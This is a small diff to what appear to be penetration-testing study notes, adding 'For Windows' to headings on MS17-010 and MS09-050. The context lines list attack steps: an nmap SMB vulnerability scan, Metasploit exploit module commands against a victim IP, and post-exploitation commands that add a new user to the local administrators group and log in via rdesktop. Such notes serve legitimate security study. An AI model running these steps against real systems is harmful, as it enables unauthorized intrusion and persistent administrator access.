@@ -1,7 +1,7 @@
 ## Note
 * Not allow in exam
 
-## MS17-010 - CVE-2017-0143
+## MS17-010 - CVE-2017-0143 - For Windows
 * Search vulnerabilites by `nmap -p 139,445 -script=smb-vuln*  victim_ip`
 * msfconsole
 * search ms17-010
@@ -24,7 +24,7 @@ Exploit
 * C:\WINNT\system32>net localgroup administrators newuser /add
 * rdesktop -u newuser -p newpass victim_ip
 
-## ms09-050 - cve2009-3103
+## ms09-050 - cve2009-3103 - For Windows
 * search ms09-050
 * use exploit/windows/smb/ms09_050_smb2_negotiate_func_index
 * set RHOST victim_ip
